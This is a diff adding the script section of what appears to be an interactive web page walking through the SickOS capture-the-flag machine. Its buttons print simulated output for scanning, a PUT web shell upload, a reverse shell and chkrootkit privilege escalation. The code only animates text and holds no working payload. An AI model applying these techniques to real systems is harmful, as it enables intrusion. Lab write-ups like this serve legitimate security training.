+for(let i=0;i<35;i++){nodes.push({x:Math.random()*width,y:Math.random()*height,vx:(Math.random()-0.5)*0.3,vy:(Math.random()-0.5)*0.3,size:Math.random()*2+1,alpha:Math.random()*0.4+0.15})}
+function drawNetwork(){ctx.clearRect(0,0,width,height);nodes.forEach(n=>{n.x+=n.vx;n.y+=n.vy;if(n.x<0)n.x=width;if(n.x>width)n.x=0;if(n.y<0)n.y=height;if(n.y>height)n.y=0;ctx.beginPath();ctx.arc(n.x,n.y,n.size,0,Math.PI*2);ctx.fillStyle='rgba(255,26,58,'+n.alpha+')';ctx.fill()});for(let i=0;i<nodes.length;i++){for(let j=i+1;j<nodes.length;j++){const dx=nodes[i].x-nodes[j].x;const dy=nodes[i].y-nodes[j].y;const dist=Math.sqrt(dx*dx+dy*dy);if(dist<180){ctx.beginPath();ctx.moveTo(nodes[i].x,nodes[i].y);ctx.lineTo(nodes[j].x,nodes[j].y);ctx.strokeStyle='rgba(255,26,58,'+(0.05*(1-dist/180))+')';ctx.stroke()}}}requestAnimationFrame(drawNetwork)}
+drawNetwork();
+const logMessages=[
+  {text:'Target Discovered',dot:'green'},
+  {text:'Ports Enumerated',dot:'red'},
+  {text:'Hidden Directory Found',dot:'orange'},
+  {text:'PUT Upload Enabled',dot:'red'},
+  {text:'Web Shell Deployed',dot:'green'},
+  {text:'Reverse Shell Obtained',dot:'orange'},
+  {text:'chkrootkit Vulnerable',dot:'red'},
+  {text:'Root Access Achieved',dot:'green'}
+];
+const heroLogs=document.getElementById('heroLogs');
+logMessages.forEach((msg,i)=>{
+  const el=document.createElement('div');
+  el.className='log-line';
+  el.style.animationDelay=(1.5+i*0.7)+'s';
+  el.innerHTML='<span class="log-dot '+msg.dot+'"></span> '+msg.text;
+  heroLogs.appendChild(el)
+});
+const floatingNav=document.getElementById('floatingNav');
+const navProgress=document.getElementById('navProgress');
+window.addEventListener('scroll',()=>{
+  const scrollY=window.scrollY;
+  const heroHeight=document.getElementById('hero').offsetHeight;
+  const docHeight=document.documentElement.scrollHeight-window.innerHeight;
+  if(scrollY>heroHeight)floatingNav.classList.add('visible');
+  else floatingNav.classList.remove('visible');
+  navProgress.style.width=Math.min((scrollY/docHeight)*100,100)+'%'
+});
+const revealElements=document.querySelectorAll('.reveal');
+const revealObserver=new IntersectionObserver((entries)=>{
+  entries.forEach(entry=>{if(entry.isIntersecting)entry.target.classList.add('visible')})
+},{threshold:0.1});
+revealElements.forEach(el=>revealObserver.observe(el));
+document.querySelectorAll('.flow-node').forEach(node=>{
+  node.addEventListener('click',()=>{
+    const wasActive=node.classList.contains('active');
+    document.querySelectorAll('.flow-node').forEach(n=>n.classList.remove('active'));
+    if(!wasActive)node.classList.add('active')
+  })
+});
+function runServiceSim(){
+  const r=document.getElementById('serviceOutput');
+  r.innerHTML='[+] Scanning target...\n[+] 22/tcp open SSH (OpenSSH 6.0p1)\n[+] 80/tcp open HTTP (lighttpd 1.4.28)\n[+] 2 ports discovered.'
+}
+function runWebEnumSim(){
+  const r=document.getElementById('webEnumOutput');
+  r.innerHTML='[+] Running Nmap http-enum...\n[+] Found: /test/ (Status: 200)\n[+] Running Gobuster...\n[+] Found: /test (Status: 200)\n[+] 1 hidden directory discovered.\n[!] Inspect /test/ for vulnerabilities.'
+}
+function runMethodSim(){
+  const r=document.getElementById('methodOutput');
+  r.innerHTML='[+] Sending OPTIONS to /test/...\n[+] Response: 200 OK\n[+] Allow: GET, POST, PUT, PROPFIND\n[!] PUT enabled! File upload possible.\n[!] PROPFIND suggests WebDAV enabled.'
+}
+function runUploadSim(){
+  const r=document.getElementById('uploadOutput');
+  r.innerHTML='[+] Creating web shell (exec.php)...\n[+] Uploading via PUT...\n[+] HTTP/1.1 200 OK\n[+] Verifying execution...\n[+] curl ...?cmd=whoami -> www-data\n[+] RCE confirmed!'
+}
+function runReverseSim(){
+  const ip=document.getElementById('revIP').value;
+  const port=document.getElementById('revPort').value;
+  const r=document.getElementById('reverseOutput');
+  r.innerHTML='[+] Starting listener on '+ip+':'+port+'...\n[+] Triggering reverse shell via web shell...\n[+] Encoding payload for HTTP...\n[+] Connection received!\n[+] www-data@sickos:/var/www/test$\n[+] Interactive shell established.'
+}
+function runPrivescSim(){
+  const r=document.getElementById('privescOutput');
+  r.innerHTML='[+] Found: chkrootkit 0.49 (vulnerable)\n[+] Creating /tmp/update with reverse shell payload...\n[+] chmod +x /tmp/update\n[+] Starting Netcat listener...\n[+] Waiting for cron execution...\n[!] Root shell received!\nroot@sickos:~# whoami\nroot'
+}
+</script>
+</body>
+</html>
